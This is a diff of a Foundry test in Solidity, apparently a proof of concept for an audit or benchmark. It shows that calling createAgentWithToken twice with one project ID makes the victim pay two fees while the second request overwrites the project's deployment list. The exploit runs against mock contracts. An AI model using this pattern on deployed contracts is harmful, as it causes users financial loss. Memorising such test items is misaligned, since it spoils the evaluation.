@@ -1,60 +1,63 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
 contract Exploit_205_L03_r1 is ExhibitHarness {
-    address internal constant USER = address(0xB0B);
-    address internal constant WORKER1 = address(0x1111);
-    address internal constant WORKER2 = address(0x2222);
-
-    string internal constant PROPOSAL = "base64Proposal";
-    string internal constant URL1 = "https://one.example";
-    string internal constant URL2 = "https://two.example";
+    address constant VICTIM = address(0xBEEF);
+    address constant ATTACKER = address(0xCAFE);
+    uint256 constant FEE = 100 ether;
 
     function exploit() internal override {
-        _impact("token_decimals", 18);
-        _impact("cond_specific_timing", 1);
+        bytes32 pid = keccak256("project-l03");
 
-        _victim(USER);
-        _attacker(address(this));
+        _setup();
+        _victim(VICTIM);
+        _attacker(ATTACKER);
         _protocol(address(blueprint));
-        _measureToken(address(mockToken));
+        _impact("token_decimals", 18);
 
-        _setupPayment();
+        bytes32 req1 = _create(VICTIM, pid, "https://a");
+        (bool ok2, bytes32 req2) = _tryCreate(VICTIM, pid, "https://b");
 
-        bytes32 pid = bytes32(uint256(0x1234));
-
-        vm.prank(USER);
-        bytes32 req1 = blueprint.createProjectIDAndPrivateDeploymentRequest(pid, PROPOSAL, WORKER1, URL1);
-
-        bool secondOk;
-        vm.prank(USER);
-        try blueprint.createProjectIDAndPrivateDeploymentRequest(pid, PROPOSAL, WORKER2, URL2) returns (bytes32 req2) {
-            secondOk = true;
-            assertEq(req2, req1, "request IDs did not collide");
-
-            bool proofOk;
-            vm.prank(WORKER1);
-            try blueprint.submitProofOfDeployment(pid, req1, "proof") {
-                proofOk = true;
-            } catch {
-                proofOk = false;
-            }
-            assertFalse(proofOk, "first worker still able to submit proof");
-        } catch {
-            secondOk = false;
-        }
-
-        assertTrue(secondOk, "second private deployment request reverted; no collision");
+        assertTrue(ok2, "second createAgentWithToken reverted; overwrite impossible");
+        assertTrue(req1 != req2, "request IDs must differ");
+        assertEq(mockToken.balanceOf(VICTIM), 800 ether, "victim should have paid two create fees");
+        _assertOverwritten(pid, req2);
     }
 
-    function _setupPayment() private {
+    function _setup() private {
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 1e18);
+        blueprint.setCreateAgentTokenCost(address(mockToken), FEE);
 
-        mockToken.mint(USER, 10e18);
-        vm.prank(USER);
+        mockToken.mint(VICTIM, 1000 ether);
+        vm.prank(VICTIM);
         mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
+    function _create(address user, bytes32 pid, string memory url) private returns (bytes32) {
+        vm.prank(user);
+        return blueprint.createAgentWithToken(pid, "proposal", address(0), url, address(mockToken));
+    }
+
+    function _tryCreate(address user, bytes32 pid, string memory url) private returns (bool, bytes32) {
+        vm.prank(user);
+        (bool ok, bytes memory ret) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "createAgentWithToken(bytes32,string,address,string,address)",
+                pid,
+                "proposal",
+                address(0),
+                url,
+                address(mockToken)
+            )
+        );
+        if (!ok) return (false, bytes32(0));
+        return (true, abi.decode(ret, (bytes32)));
+    }
+
+    function _assertOverwritten(bytes32 pid, bytes32 req2) private {
+        (,, bytes32[] memory list) = blueprint.getProjectInfo(pid);
+        assertEq(list.length, 1, "project should have one deployment id");
+        assertEq(list[0], req2, "project deployment list overwritten by second request");
     }
 }
